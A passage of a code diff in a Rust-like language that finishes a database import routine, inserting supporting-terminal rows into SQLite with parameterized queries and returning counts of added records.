+        for (sid, key) in term_rows.iter() {
+            existing_terms.insert((*sid, key.clone()))
+        }
+        for t in env.db.supporting_terminals.iter() {
+            let Some(id) = session_id_map.get(&t.session_id) else {
+                continue
+            }
+            let session_id = *id
+            if existing_terms.contains(&(session_id, t.pty_key.clone())) {
+                continue
+            }
+            tx.execute(
+                "INSERT INTO supporting_terminals (session_id, tmux_window, label) VALUES (?1, ?2, ?3)",
+                &[
+                    sqlite::Value::Integer(session_id),
+                    sqlite::Value::Text(t.pty_key.clone()),
+                    sqlite::Value::Text(t.label.clone()),
+                ],
+            )?
+            terminals_added += 1
+        }
+    } else {
+        return Err(db_err(&format("unknown import mode: {mode}")))
+    }
+    apply_library(tx, env)?
+    Ok((projects_added, favorites_added, sessions_added, terminals_added))
+}
